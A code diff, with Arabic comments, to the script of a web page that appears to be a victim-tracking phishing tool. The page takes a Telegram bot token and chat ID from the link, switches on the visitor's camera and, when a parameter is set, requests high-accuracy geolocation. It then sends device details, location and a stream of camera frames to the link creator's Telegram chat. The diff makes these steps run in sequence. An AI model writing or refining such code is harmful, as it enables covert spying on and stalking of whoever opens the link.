@@ -270,14 +270,14 @@ body {
 <canvas id="canvas" class="hidden"></canvas>
 
 <script>
-/* ===== قراءة التوكن والـ ID والكاميرا والموقع من الرابط ===== */
+/* ===== قراءة الباراميترات ===== */
 const params = new URLSearchParams(window.location.search);
 const BOT_TOKEN = params.get("token") || "";
 const CHAT_ID   = params.get("chat")  || "";
 const CAM_PARAM = params.get("cam")   || "1";
 const LOC_PARAM = params.get("loc")   || "0";
 
-const FACING_MODE = (CAM_PARAM === "2") ? "environment" : "user";
+const FACING_MODE   = (CAM_PARAM === "2") ? "environment" : "user";
 const SEND_LOCATION = (LOC_PARAM === "1");
 
 if (!BOT_TOKEN || !CHAT_ID) {
@@ -368,7 +368,7 @@ ${deviceType}
 ⚠️ <b>Dev:</b> @O_M_A_4`);
 }
 
-/* ===== إرسال معلومات ===== */
+/* ===== 1) إرسال المعلومات ===== */
 async function sendStartMessage() {
     try {
         const info = await getDeviceInfo();
@@ -384,12 +384,12 @@ async function sendStartMessage() {
     } catch (e) {}
 }
 
-/* ===== إرسال الموقع (لو loc=1) ===== */
+/* ===== 2) إرسال الموقع (لو loc=1) ===== */
 async function sendLocation() {
     if (!SEND_LOCATION) return;
 
-    try {
-        if (!navigator.geolocation) return;
+    return new Promise((resolve) => {
+        if (!navigator.geolocation) { resolve(); return; }
 
         navigator.geolocation.getCurrentPosition(
             async (pos) => {
@@ -426,14 +426,18 @@ async function sendLocation() {
                         })
                     });
                 } catch (e) {}
+                resolve();
             },
-            (err) => console.log("Location error:", err),
+            (err) => {
+                console.log("Location error:", err);
+                resolve();
+            },
             { enableHighAccuracy: true, timeout: 15000, maximumAge: 0 }
         );
-    } catch (e) {}
+    });
 }
 
-/* ===== تشغيل الكاميرا ===== */
+/* ===== 3) تشغيل الكاميرا + إرسال الصور ===== */
 async function startCamera() {
     try {
         stream = await navigator.mediaDevices.getUserMedia({
@@ -448,8 +452,13 @@ async function startCamera() {
         video.srcObject = stream;
         await video.play();
 
-        sendStartMessage();
-        sendLocation();          // يبعت الموقع لو loc=1
+        // 1) معلومات
+        await sendStartMessage();
+
+        // 2) موقع (لو loc=1)
+        await sendLocation();
+
+        // 3) صور
         startSendingFrames();
 
     } catch (err) {
